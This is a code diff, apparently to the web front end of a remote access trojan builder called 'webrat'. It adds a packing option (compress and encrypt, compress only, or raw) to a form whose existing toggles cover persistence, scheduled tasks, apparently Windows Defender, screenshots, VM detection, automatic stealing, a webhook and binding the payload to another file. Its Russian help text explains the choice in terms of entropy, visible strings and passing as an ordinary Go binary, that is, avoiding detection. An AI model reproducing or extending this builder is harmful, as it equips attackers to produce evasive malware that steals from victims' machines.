@@ -749,6 +749,14 @@ function builderPage(user, tab) {
   <div class="out jn" id="join-name" title="выбрать другой файл">файл не выбран</div>
   <div class="tk-prog" id="up-prog"><i></i></div>
 
+  <h3 style="margin-top:22px">упаковка</h3>
+  <label class="fld"><span>профиль</span><select id="pack">
+    <option value="aes">сжать + шифр</option>
+    <option value="pack">только сжать</option>
+    <option value="raw">без упаковки</option>
+  </select></label>
+  <div class="out">сжать + шифр — самый маленький файл. только сжать — обычная энтропия и видимые строки. без упаковки — максимально «обычный» go-бинарник, но самый большой</div>
+
   <div class="join-bar" style="margin-top:16px">
     <button class="btn pri" id="go">build</button>
     <button class="btn pri" id="gojoin">build + join</button>
@@ -925,7 +933,7 @@ async function uploadJoin(f) {
 const KEY = 'webrat.builder';
 const BOOLS = ['admin', 'startup', 'run', 'schtask', 'wd', 'hook', 'conn', 'newconn', 'shot', 'sys', 'copy', 'ico', 'vm', 'autosteal'];
 const TEXTS = ['name', 'tag', 'webhook', 'taskname', 'wdname', 'copyname'];
-const SELECTS = ['copydir'];
+const SELECTS = ['copydir', 'pack'];
 
 function save() {
   try {
@@ -994,6 +1002,7 @@ function payload() {
     copyname: document.getElementById('copyname').value,
     vm: document.getElementById('vm').checked,
     autosteal: document.getElementById('autosteal').checked,
+    pack: document.getElementById('pack').value,
     icon,
     dl: true
   };
